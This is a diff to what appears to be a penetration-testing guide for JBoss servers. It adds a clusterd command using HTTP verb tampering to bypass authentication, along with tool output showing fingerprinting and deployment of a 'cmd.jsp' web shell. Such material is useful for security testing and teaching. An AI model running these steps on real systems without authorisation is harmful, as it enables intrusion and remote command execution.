@@ -77,7 +77,38 @@ To attempt deployment on an interface use a command like the following (be sure 
 
 This will deploy the file `cmd.jsp` using the JMXInvokerServlet interface. This basically serializes and sends raw binary Java objects to the `/invoker/JMXInvokerServlet` interface. Clusterd will report back and tell you the URL path where your malicious command shell can be accessed.
 
-If JBoss v4 is detected and prompting for authentication, be sure to attempt the HTTP verb tampering attack using the switch `--verb-tamper` in clusterd, or manually replace the HTTP verb with HEAD.
+If JBoss v4 is detected and prompting for authentication, be sure to attempt the HTTP verb tampering attack using the switch `--verb-tamper` in clusterd, or manually replace the HTTP verb with HEAD.  An example of this module is as follows:
+
+```
+./clusterd.py -i localhost -a jboss -v4 --verb-tamper ./src/lib/resources/cmd.jsp
+
+		clusterd/0.4 - clustered attack toolkit
+			[Supporting 7 platforms]
+
+[2015-01-25 12:24PM] Started at 2015-01-25 12:24PM
+[2015-01-25 12:24PM] Servers' OS hinted at windows
+[2015-01-25 12:24PM] Fingerprinting host '192.168.1.138'
+[2015-01-25 12:24PM] Server hinted at 'jboss'
+[2015-01-25 12:24PM] Checking jboss version 4.0 JBoss JMX Console...
+[2015-01-25 12:24PM] Checking jboss version 4.0 JBoss Web Console...
+[2015-01-25 12:24PM] Checking jboss version Any JBoss EJB Invoker Servlet...
+[2015-01-25 12:24PM] Checking jboss version Any JBoss HTTP Headers (Unreliable)...
+[2015-01-25 12:24PM] Checking jboss version Any JBoss JMX Invoker Servlet...
+[2015-01-25 12:24PM] Checking jboss version Any JBoss RMI Interface...
+[2015-01-25 12:24PM] Checking jboss version Any JBoss Status Page...
+[2015-01-25 12:24PM] Matched 7 fingerprints for service jboss
+[2015-01-25 12:24PM] 	JBoss JMX Console (version 4.0)
+[2015-01-25 12:24PM] 	JBoss Web Console (version 4.0)
+[2015-01-25 12:24PM] 	JBoss EJB Invoker Servlet (version Any)
+[2015-01-25 12:24PM] 	JBoss HTTP Headers (Unreliable) (version 4.0)
+[2015-01-25 12:24PM] 	JBoss JMX Invoker Servlet (version Any)
+[2015-01-25 12:24PM] 	JBoss RMI Interface (version Any)
+[2015-01-25 12:24PM] 	JBoss Status Page (version Any)
+[2015-01-25 12:24PM] Fingerprinting completed.
+[2015-01-25 12:24PM] Vulnerable to verb tampering, attempting to deploy...
+[2015-01-25 12:24PM] Successfully deployed /home/bryan/tools/clusterd/src/lib/resources/cmd.jsp
+[2015-01-25 12:24PM] Finished at 2015-01-25 12:24PM
+```
 
 ## Troubleshooting and Manual Exploitation
 
